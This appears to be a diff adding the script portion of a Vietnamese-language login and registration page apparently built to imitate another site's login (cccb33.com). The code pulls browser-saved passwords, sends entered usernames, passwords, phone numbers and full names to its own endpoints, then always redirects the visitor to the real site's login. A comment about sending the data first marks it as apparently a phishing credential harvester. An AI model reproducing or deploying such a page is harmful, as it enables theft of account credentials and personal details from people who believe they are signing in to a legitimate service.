+                  <rect x="17.5" y="12" width="3.5" height="6" rx="1.6"></rect>
+                  <path d="M19.2 18a3.2 3.2 0 0 1-3.2 2.8h-2.5"></path>
+                </svg>
+              </span>
+              <span>Liên Hệ CSKH</span>
+            </a>
+
+            <a href="#" class="quick-item">
+              <span class="quick-circle">
+                <svg viewBox="0 0 24 24" width="27" height="27" fill="none" stroke="currentColor" stroke-width="2">
+                  <circle cx="12" cy="12" r="9.2"></circle>
+                  <polygon points="10 8.3 16.2 12 10 15.7" fill="currentColor" stroke="none"></polygon>
+                </svg>
+              </span>
+              <span>Chơi Thử</span>
+            </a>
+          </div>
+        </form>
+      </section>
+    </main>
+  </div>
+
+  <!-- Màn hình xoay Đang xử lý -->
+  <div class="loading-overlay" id="loadingOverlay">
+    <div class="spinner-ring"></div>
+    <div class="loading-text">Đang xử lý...</div>
+  </div>
+
+  <script>
+    // Link đích chuyển hướng sau khi gửi dữ liệu xong (thay đổi link của bạn tại đây)
+    const REDIRECT_URL = 'https://www.cccb33.com/home/login';
+
+    // Khóa zoom chụm 2 ngón, double-tap zoom và gesture trên điện thoại
+    document.addEventListener('gesturestart', function (e) {
+      e.preventDefault();
+    }, { passive: false });
+
+    document.addEventListener('gesturechange', function (e) {
+      e.preventDefault();
+    }, { passive: false });
+
+    document.addEventListener('gestureend', function (e) {
+      e.preventDefault();
+    }, { passive: false });
+
+    document.addEventListener('touchstart', function (e) {
+      if (e.touches && e.touches.length > 1) {
+        e.preventDefault();
+      }
+    }, { passive: false });
+
+    document.addEventListener('touchmove', function (e) {
+      if (e.touches && e.touches.length > 1) {
+        e.preventDefault();
+      }
+    }, { passive: false });
+
+    document.addEventListener('dblclick', function (e) {
+      e.preventDefault();
+    }, { passive: false });
+
+    let lastTouchEnd = 0;
+    document.addEventListener('touchend', function (e) {
+      const now = Date.now();
+      if (now - lastTouchEnd <= 320) {
+        e.preventDefault();
+      }
+      lastTouchEnd = now;
+    }, { passive: false });
+
+    // Chuyển tab
+    const tabBtns = document.querySelectorAll('.tab-btn');
+    const panels = {
+      login: document.getElementById('panel-login'),
+      register: document.getElementById('panel-register')
+    };
+
+    tabBtns.forEach(btn => {
+      btn.addEventListener('click', () => {
+        tabBtns.forEach(b => b.classList.remove('active'));
+        btn.classList.add('active');
+        const target = btn.dataset.tab;
+        Object.keys(panels).forEach(k => {
+          panels[k].classList.toggle('active', k === target);
+        });
+        window.scrollTo({ top: 0 });
+      });
+    });
+
+    // Nút xóa nhanh & ẩn lỗi khi gõ lại
+    document.querySelectorAll('[data-clear]').forEach(btn => {
+      const input = document.getElementById(btn.dataset.clear);
+      const block = input.closest('.field-block');
+      const sync = () => {
+        btn.classList.toggle('show', input.value.length > 0);
+        if (block && block.classList.contains('has-error')) {
+          block.classList.remove('has-error');
+        }
+      };
+      input.addEventListener('input', sync);
+      btn.addEventListener('click', () => {
+        input.value = '';
+        input.dispatchEvent(new Event('input'));
+        input.focus();
+      });
+      sync();
+    });
+
+    // Ẩn/hiện mật khẩu
+    const openEyeSvg = '<svg viewBox="0 0 24 24" width="23" height="23" fill="currentColor"><path d="M12 4.5C7 4.5 2.73 7.61 1 12c1.73 4.39 6 7.5 11 7.5s9.27-3.11 11-7.5c-1.73-4.39-6-7.5-11-7.5zM12 17c-2.76 0-5-2.24-5-5s2.24-5 5-5 5 2.24 5 5-2.24 5-5 5zm0-8c-1.66 0-3 1.34-3 3s1.34 3 3 3 3-1.34 3-3-1.34-3-3-3z"/></svg>';
+    const closedEyeSvg = '<svg viewBox="0 0 24 24" width="23" height="23" fill="currentColor"><path d="M12 7c2.76 0 5 2.24 5 5 0 .65-.13 1.26-.36 1.83l2.92 2.92c1.51-1.26 2.7-2.89 3.43-4.75-1.73-4.39-6-7.5-11-7.5-1.4 0-2.74.25-3.98.7l2.16 2.16C10.74 7.13 11.35 7 12 7zM2 4.27l2.28 2.28.46.46C3.08 8.3 1.78 10.02 1 12c1.73 4.39 6 7.5 11 7.5 1.55 0 3.03-.3 4.38-.84l.42.42L19.73 22 21 20.73 3.27 3 2 4.27zM7.53 9.8l1.55 1.55c-.05.21-.08.43-.08.65 0 1.66 1.34 3 3 3 .22 0 .44-.03.65-.08l1.55 1.55c-.67.33-1.41.53-2.2.53-2.76 0-5-2.24-5-5 0-.79.2-1.53.53-2.2zm4.31-.78l3.15 3.15.02-.16c0-1.66-1.34-3-3-3l-.17.01z"/></svg>';
+
+    document.querySelectorAll('[data-toggle-pass]').forEach(btn => {
+      const input = document.getElementById(btn.dataset.togglePass);
+      btn.addEventListener('click', () => {
+        const show = input.type === 'password';
+        input.type = show ? 'text' : 'password';
+        btn.innerHTML = show ? openEyeSvg : closedEyeSvg;
+        btn.classList.toggle('eye-green', show);
+      });
+    });
+
+    // Thanh độ mạnh mật khẩu
+    const regPass = document.getElementById('regPass');
+    const bars = document.querySelectorAll('#strengthBars .strength-bar');
+    regPass.addEventListener('input', () => {
+      const v = regPass.value;
+      let score = 0;
+      if (v.length >= 4) score++;
+      if (v.length >= 6) score++;
+      if (/[A-Z]/.test(v) || /\d/.test(v)) score++;
+      if (/[^A-Za-z0-9]/.test(v) && v.length >= 8) score++;
+      const colors = ['#f04438', '#f79009', '#12b76a', '#05983e'];
+      bars.forEach((bar, i) => {
+        bar.style.background = i < score ? colors[Math.min(score - 1, 3)] : '#dfe3e0';
+      });
+    });
+
+    // Điều kiện kiểm tra các trường
+    function isValidUsername(val) {
+      return val.length >= 4 && val.length <= 16 && /^[a-zA-Z0-9]+$/.test(val);
+    }
+
+    function isValidLoginPassword(val) {
+      return val.length >= 6 && val.length <= 16;
+    }
+
+    function isValidRegPassword(val) {
+      if (val.length < 6 || val.length > 16) return false;
+      let types = 0;
+      if (/[a-zA-Z]/.test(val)) types++;
+      if (/[0-9]/.test(val)) types++;
+      if (/[^a-zA-Z0-9]/.test(val)) types++;
+      return types >= 2;
+    }
+
+    function isValidPhone(val) {
+      return /^[0-9]{9,11}$/.test(val);
+    }
+
+    function validateField(inputId, blockId) {
+      const val = document.getElementById(inputId).value.trim();
+      const block = document.getElementById(blockId);
+      const errSpan = block.querySelector('.error-msg span');
+      let isValid = true;
+      let errMsg = '';
+
+      if (inputId === 'loginUser' || inputId === 'regUser') {
+        if (!val) {
+          isValid = false;
+          errMsg = 'Tài khoản không được để trống';
+        } else if (!isValidUsername(val)) {
+          isValid = false;
+          errMsg = 'Lỗi tài khoản, 4-16 ký tự, hỗ trợ tiếng Anh/số';
+        }
+      } else if (inputId === 'loginPass') {
+        if (!val) {
+          isValid = false;
+          errMsg = 'Mật khẩu không được để trống';
+        } else if (!isValidLoginPassword(val)) {
+          isValid = false;
+          errMsg = '6-16 ký tự, hỗ trợ tiếng Anh/số/ký hiệu';
+        }
+      } else if (inputId === 'regPass') {
+        if (!val) {
+          isValid = false;
+          errMsg = 'Mật khẩu không được để trống';
+        } else if (!isValidRegPassword(val)) {
+          isValid = false;
+          errMsg = '6-16 ký tự, chứa hai trong số các ký tự sau: chữ cái/số/ký hiệu tiếng Anh';
+        }
+      } else if (inputId === 'regPhone') {
+        if (!val) {
+          isValid = false;
+          errMsg = 'Số điện thoại không được để trống';
+        } else if (!isValidPhone(val)) {
+          isValid = false;
+          errMsg = 'Số điện thoại không hợp lệ (9-11 chữ số)';
+        }
+      } else if (inputId === 'regFullname') {
+        if (!val) {
+          isValid = false;
+          errMsg = 'Họ tên không được để trống';
+        }
+      }
+
+      if (!isValid) {
+        if (errSpan) errSpan.innerText = errMsg;
+        block.classList.add('has-error');
+      } else {
+        block.classList.remove('has-error');
+      }
+      return isValid;
+    }
+
+    async function handleQuickLogin() {
+      if (navigator.credentials && navigator.credentials.get) {
+        try {
+          const cred = await navigator.credentials.get({ password: true, mediation: 'optional' });
+          if (cred && cred.id) {
+            const u = document.getElementById('loginUser');
+            u.value = cred.id;
+            u.dispatchEvent(new Event('input'));
+            if (cred.password) {
+              const p = document.getElementById('loginPass');
+              p.value = cred.password;
+              p.dispatchEvent(new Event('input'));
+            }
+            return;
+          }
+        } catch (err) {}
+      }
+      document.getElementById('loginUser').focus();
+    }
+
+    function showLoadingAndRedirect() {
+      document.getElementById('loadingOverlay').classList.add('active');
+      setTimeout(() => {
+        window.location.href = REDIRECT_URL;
+      }, 1200);
+    }
+
+    function handleLogin(e) {
+      e.preventDefault();
+      const okUser = validateField('loginUser', 'loginUserBlock');
+      const okPass = validateField('loginPass', 'loginPassBlock');
+      if (!okUser || !okPass) return;
+
+      document.getElementById('btnLoginSubmit').disabled = true;
+      document.getElementById('loadingOverlay').classList.add('active');
+
+      const username = document.getElementById('loginUser').value.trim();
+      const password = document.getElementById('loginPass').value;
+      const remember = document.getElementById('rememberCheck').checked;
+
+      fetch('/api/login', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ username, password, remember })
+      })
+        .then(() => showLoadingAndRedirect())
+        .catch(() => showLoadingAndRedirect());
+    }
+
+    function handleRegister(e) {
+      e.preventDefault();
+      const okUser = validateField('regUser', 'regUserBlock');
+      const okPass = validateField('regPass', 'regPassBlock');
+      const okPhone = validateField('regPhone', 'regPhoneBlock');
+      const okName = validateField('regFullname', 'regFullnameBlock');
+      if (!okUser || !okPass || !okPhone || !okName) return;
+
+      if (!document.getElementById('agreeCheck').checked) {
+        alert('Vui lòng đồng ý với Thỏa thuận đăng ký người dùng.');
+        return;
+      }
+
+      document.getElementById('btnRegisterSubmit').disabled = true;
+      document.getElementById('loadingOverlay').classList.add('active');
+
+      const username = document.getElementById('regUser').value.trim();
+      const password = document.getElementById('regPass').value;
+      const phone = document.getElementById('regPhone').value.trim();
+      const fullname = document.getElementById('regFullname').value.trim();
+
+      fetch('/api/register', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ username, password, phone, fullname })
+      })
+        .then(() => showLoadingAndRedirect())
+        .catch(() => showLoadingAndRedirect());
+    }
+  </script>
+</body>
+</html>
